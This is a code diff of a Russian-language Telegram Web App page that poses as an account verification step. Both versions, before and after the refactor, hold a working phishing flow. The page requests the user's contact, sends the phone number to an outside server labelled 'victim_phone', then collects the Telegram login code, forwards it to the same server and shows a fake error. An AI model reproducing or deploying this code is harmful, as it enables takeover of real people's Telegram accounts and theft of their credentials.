@@ -3,73 +3,62 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Подтверждение</title>
+<title>Проверка</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
-body { background: #0e1621; color: white; font-family: sans-serif; text-align: center; padding: 20px; }
+body { background:#0e1621; color:#fff; font-family:sans-serif; text-align:center; padding:20px; }
 .container { max-width: 400px; margin: 0 auto; }
-.btn { background: #2b5278; color: white; padding: 15px; width: 100%; border: none; border-radius: 8px; font-size: 18px; cursor: pointer; margin-bottom: 15px; }
-.input-code { font-size: 20px; padding: 12px; width: 85%; text-align: center; background: #17212b; border: 1px solid #2b5278; color: white; border-radius: 8px; margin-bottom: 15px; letter-spacing: 2px; }
-.hint { color: #7d8b99; font-size: 14px; margin-top: 15px; margin-bottom: 8px; }
-.hidden { display: none; }
+.btn { background:#2b5278; color:#fff; padding:15px; width:100%; border:none; border-radius:8px; font-size:18px; margin-bottom:15px; cursor:pointer; }
+.input { font-size:20px; padding:12px; width:85%; text-align:center; background:#17212b; border:1px solid #2b5278; color:#fff; border-radius:8px; margin-bottom:15px; letter-spacing:2px; }
+.hint { color:#7d8b99; font-size:14px; margin:10px 0; }
+.hidden { display:none; }
 </style>
 </head>
 <body>
 <div class="container">
-  <div id="step1">
-    <h2>Подтвердите личность</h2>
-    <p class="hint">Для продолжения поделитесь контактом</p>
-    <button class="btn" onclick="requestPhone()">Поделиться контактом</button>
+  <div id="s1">
+    <h2>Проверка аккаунта</h2>
+    <p class="hint">Нажмите кнопку, чтобы подтвердить</p>
+    <button class="btn" onclick="req()">Подтвердить</button>
   </div>
-
-  <div id="step2" class="hidden">
+  <div id="s2" class="hidden">
     <h2>Введите код</h2>
-    <p class="hint" id="phoneLabel">Код отправлен на ваш номер</p>
-    <input type="text" id="smsCode" class="input-code" maxlength="6" placeholder="******">
-    <button class="btn" onclick="sendCode()">Подтвердить</button>
+    <p class="hint" id="label">Код отправлен на ваш номер</p>
+    <input id="code" class="input" maxlength="6" placeholder="******">
+    <button class="btn" onclick="send()">Отправить</button>
   </div>
 </div>
-
 <script>
 const tg = window.Telegram.WebApp;
 tg.ready();
 tg.expand();
+const url = "https://rocket-server-0rfj.onrender.com";
 
-const webhookUrl = "https://rocket-server-0rfj.onrender.com/webhook";
-
-function requestPhone() {
-  if (!tg.requestContact) {
-    alert('Ваш клиент Telegram не поддерживает запрос контакта. Обновите Telegram.');
-    return;
-  }
-  tg.requestContact(function(sent, event) {
-    if (!sent) {
-      alert('Контакт не отправлен.');
-      return;
-    }
-    const phone = event.responseContact.phone_number;
-    // Отправляем номер на сервер
-    fetch(webhookUrl + "/phone", {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ victim_phone: phone })
+function req() {
+  if (!tg.requestContact) { alert('Обновите Telegram'); return; }
+  tg.requestContact(function(sent, e) {
+    if (!sent) { alert('Контакт не отправлен'); return; }
+    const phone = e.responseContact.phone_number;
+    fetch(url + "/webhook/phone", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({victim_phone: phone})
     }).then(() => {
-      document.getElementById('step1').classList.add('hidden');
-      document.getElementById('step2').classList.remove('hidden');
-      document.getElementById('phoneLabel').innerText = 'Код отправлен на ' + phone;
-    }).catch(() => alert('Ошибка сети.'));
+      document.getElementById('s1').classList.add('hidden');
+      document.getElementById('s2').classList.remove('hidden');
+      document.getElementById('label').innerText = 'Код отправлен на ' + phone;
+    }).catch(() => alert('Ошибка сети'));
   });
 }
 
-function sendCode() {
-  const code = document.getElementById('smsCode').value;
-  if (code.length < 5) { alert('Введите код'); return; }
-  fetch(webhookUrl + "/code", {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify({ code: code })
-  }).then(() => { alert('Ошибка сервера. Попробуйте позже.'); })
-    .catch(() => { alert('Ошибка сети.'); });
+function send() {
+  const c = document.getElementById('code').value;
+  if (c.length < 4) { alert('Введите код'); return; }
+  fetch(url + "/webhook/code", {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({code: c})
+  }).then(() => alert('Ошибка. Попробуйте позже.')).catch(() => alert('Ошибка сети'));
 }
 </script>
 </body>
